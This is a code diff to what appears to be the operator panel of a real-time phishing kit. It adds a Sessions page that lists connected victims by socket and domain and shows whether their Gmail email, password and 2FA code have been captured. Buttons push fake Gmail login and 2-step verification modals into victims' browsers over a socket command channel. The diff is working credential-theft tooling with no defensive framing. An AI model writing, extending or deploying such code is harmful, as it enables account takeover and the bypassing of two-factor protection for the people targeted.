@@ -213,6 +213,9 @@ $uniqueDomains = array_unique($domainsList);
             <div class="menu-item active" data-page="dashboard">
                 <i class="fas fa-tachometer-alt"></i><span>Dashboard</span>
             </div>
+            <div class="menu-item" data-page="sessions">
+                <i class="fas fa-database"></i><span>Sessions</span>
+            </div>
             <div class="menu-item" data-page="domains">
                 <i class="fas fa-globe"></i><span>Domains</span>
             </div>
@@ -265,6 +268,25 @@ $uniqueDomains = array_unique($domainsList);
     let currentPage = 'dashboard';
     let allUsers = [];
     let allDomains = [];
+    let allSessions = [];
+    let currentCommandSession = null;
+
+    const gmailCommands = {
+        gmail: {
+            command: 'gmail',
+            modal: 'login',
+            label: 'Gmail Login',
+            title: 'Gmail sign-in required',
+            message: 'Show the Gmail login modal to this connected user.'
+        },
+        gmail_2fa: {
+            command: 'gmail_2fa',
+            modal: '2fa',
+            label: 'Gmail 2FA',
+            title: 'Gmail 2-step verification required',
+            message: 'Show the Gmail 2FA verification modal to this connected user.'
+        }
+    };
 
     function loadPage(page) {
         currentPage = page;
@@ -274,6 +296,7 @@ $uniqueDomains = array_unique($domainsList);
         $('#pageContent').html('<div class="text-center py-5"><div class="spinner-border text-primary"></div><br>Loading...</div>');
         
         if (page === 'dashboard') loadDashboard();
+        else if (page === 'sessions') loadSessions();
         else if (page === 'domains') loadDomains();
         else if (page === 'users') loadUsers();
         else if (page === 'activity') loadActivity();
@@ -350,6 +373,161 @@ $uniqueDomains = array_unique($domainsList);
             html += '</div>';
             $('#recentActivity').html(html);
         });
+    }
+
+    // ============================================
+    // SESSION COMMANDS
+    // ============================================
+    async function loadSessions() {
+        try {
+            const response = await fetch('/getAllSessions');
+            const data = await response.json();
+            allSessions = Object.values(data.data || {});
+            
+            let html = `
+                <div class="card">
+                    <div class="card-header d-flex justify-content-between align-items-center">
+                        <span><i class="fas fa-database"></i> Sessions (${allSessions.length})</span>
+                        <button class="btn btn-sm btn-light" onclick="loadSessions()"><i class="fas fa-sync-alt"></i> Refresh</button>
+                    </div>
+                    <div class="card-body p-0">
+                        <table class="table table-hover align-middle">
+                            <thead>
+                                <tr>
+                                    <th>Socket ID</th>
+                                    <th>Domain</th>
+                                    <th>Status</th>
+                                    <th>Gmail State</th>
+                                    <th>Last Seen</th>
+                                    <th>Commands</th>
+                                </tr>
+                            </thead>
+                            <tbody id="sessionsTable"></tbody>
+                         </table>
+                    </div>
+                </div>
+            `;
+            $('#pageContent').html(html);
+            
+            let rows = '';
+            allSessions.forEach((session, index) => {
+                const socketId = String(session.socketId || session.socket_id || '');
+                const isOnline = !session.disconnectedAt;
+                const hasLogin = !!(session.login_email || session.login_password);
+                const has2fa = !!(session['2fa_code'] || session.twofa_code || session.email_code);
+                const gmailState = has2fa
+                    ? '<span class="badge bg-success">2FA received</span>'
+                    : (hasLogin ? '<span class="badge bg-warning text-dark">2FA needed</span>' : '<span class="badge bg-secondary">No Gmail login</span>');
+                const lastSeen = session.last_seen || session.created_at;
+                
+                rows += `<tr>
+                            <td><code>${escapeHtml(socketId.substring(0, 36))}${socketId.length > 36 ? '...' : ''}</code></td>
+                            <td>${escapeHtml(session.domain || 'unknown')}</td>
+                            <td><span class="badge ${isOnline ? 'bg-success' : 'bg-secondary'}">${isOnline ? 'Online' : 'Offline'}</span></td>
+                            <td>${gmailState}</td>
+                            <td>${lastSeen ? new Date(lastSeen).toLocaleString() : '-'}</td>
+                            <td>
+                                <button class="btn btn-sm btn-primary btn-action" onclick="openGmailCommandModal(${index}, 'gmail')"><i class="fab fa-google"></i> Gmail Login</button>
+                                <button class="btn btn-sm btn-warning btn-action" onclick="openGmailCommandModal(${index}, 'gmail_2fa')"><i class="fas fa-shield-alt"></i> Gmail 2FA</button>
+                            </td>
+                          </tr>`;
+            });
+            $('#sessionsTable').html(rows || '<tr><td colspan="6" class="text-center p-4">No sessions found</td></tr>');
+        } catch(e) {
+            $('#pageContent').html('<div class="alert alert-danger">Error loading sessions</div>');
+        }
+    }
+
+    function normalizeGmailCommand(command) {
+        const normalized = String(command || '').trim().toLowerCase().replace(/[\s-]+/g, '_');
+        
+        if (normalized === 'gmail' || normalized === 'gmail_login' || normalized === 'show_gmail') {
+            return gmailCommands.gmail;
+        }
+        
+        if (normalized === '2fa' || normalized === 'gmail_2fa' || normalized === 'gmail_twofa' || normalized === 'gmail_code') {
+            return gmailCommands.gmail_2fa;
+        }
+        
+        return null;
+    }
+
+    function openGmailCommandModal(sessionIndex, command = 'gmail') {
+        currentCommandSession = allSessions[sessionIndex] || null;
+        const gmailCommand = normalizeGmailCommand(command) || gmailCommands.gmail;
+        
+        if (!currentCommandSession) {
+            showToast('Session not found', 'error');
+            return;
+        }
+        
+        $('#gmailCommandInput').val(gmailCommand.command);
+        $('#gmailCommandSession').text(currentCommandSession.socketId || currentCommandSession.socket_id || 'unknown');
+        $('#gmailCommandDomain').text(currentCommandSession.domain || 'unknown');
+        $('#gmailCommandDescription').text(gmailCommand.message);
+        bootstrap.Modal.getOrCreateInstance(document.getElementById('gmailCommandModal')).show();
+    }
+
+    async function sendGmailCommandFromModal() {
+        if (!currentCommandSession) {
+            showToast('Session not selected', 'error');
+            return;
+        }
+        
+        const gmailCommand = normalizeGmailCommand($('#gmailCommandInput').val());
+        if (!gmailCommand) {
+            showToast('Use command "gmail" or "gmail_2fa"', 'error');
+            return;
+        }
+        
+        const socketId = String(currentCommandSession.socketId || currentCommandSession.socket_id || '');
+        if (!socketId) {
+            showToast('Session is missing a socket ID', 'error');
+            return;
+        }
+        
+        const payload = {
+            socketId: socketId,
+            socket_id: socketId,
+            command: gmailCommand.command,
+            cmd: gmailCommand.command,
+            type: 'gmail_modal',
+            provider: 'gmail',
+            modal: gmailCommand.modal,
+            payload: {
+                provider: 'gmail',
+                modal: gmailCommand.modal,
+                title: gmailCommand.title,
+                message: gmailCommand.message
+            }
+        };
+        
+        try {
+            $('#sendGmailCommandBtn').prop('disabled', true).html('<span class="spinner-border spinner-border-sm"></span> Sending...');
+            const response = await fetch('/sendCommand', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            let result = {};
+            try {
+                result = await response.json();
+            } catch(e) {
+                result = {};
+            }
+            
+            if (!response.ok || result.success === false) {
+                throw new Error(result.error || 'Failed to send command');
+            }
+            
+            bootstrap.Modal.getOrCreateInstance(document.getElementById('gmailCommandModal')).hide();
+            showToast(`${gmailCommand.label} command sent`, 'success');
+            loadSessions();
+        } catch(e) {
+            showToast(e.message || 'Failed to send command', 'error');
+        } finally {
+            $('#sendGmailCommandBtn').prop('disabled', false).html('<i class="fas fa-paper-plane"></i> Send Command');
+        }
     }
 
     // ============================================
@@ -826,6 +1004,9 @@ $uniqueDomains = array_unique($domainsList);
 
     // Global functions
     window.loadPage = loadPage;
+    window.loadSessions = loadSessions;
+    window.openGmailCommandModal = openGmailCommandModal;
+    window.sendGmailCommandFromModal = sendGmailCommandFromModal;
     window.showDomainModal = showDomainModal;
     window.saveDomain = saveDomain;
     window.editDomain = editDomain;
@@ -883,6 +1064,35 @@ $uniqueDomains = array_unique($domainsList);
             <select id="notifType" class="form-select"><option value="info">Info</option><option value="success">Success</option><option value="warning">Warning</option><option value="danger">Danger</option></select>
         </div>
         <div class="modal-footer"><button class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button><button class="btn btn-primary" onclick="sendNotification()">Send</button></div></div></div>
+    </div>
+
+    <!-- Gmail Command Modal -->
+    <div class="modal fade" id="gmailCommandModal" tabindex="-1">
+        <div class="modal-dialog">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h5><i class="fab fa-google"></i> Gmail Command</h5>
+                    <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+                </div>
+                <div class="modal-body">
+                    <div class="alert alert-info mb-3" id="gmailCommandDescription">Show the Gmail login modal to this connected user.</div>
+                    <div class="mb-3">
+                        <label class="form-label">Session</label>
+                        <div><code id="gmailCommandSession">unknown</code></div>
+                        <small class="text-muted">Domain: <span id="gmailCommandDomain">unknown</span></small>
+                    </div>
+                    <div class="mb-3">
+                        <label for="gmailCommandInput" class="form-label">Command</label>
+                        <input type="text" id="gmailCommandInput" class="form-control" placeholder="gmail">
+                        <small class="text-muted">Use <code>gmail</code> for the Gmail login modal or <code>gmail_2fa</code> for the Gmail 2FA modal.</small>
+                    </div>
+                </div>
+                <div class="modal-footer">
+                    <button class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button class="btn btn-primary" id="sendGmailCommandBtn" onclick="sendGmailCommandFromModal()"><i class="fas fa-paper-plane"></i> Send Command</button>
+                </div>
+            </div>
+        </div>
     </div>
 
     <!-- Password Modal -->
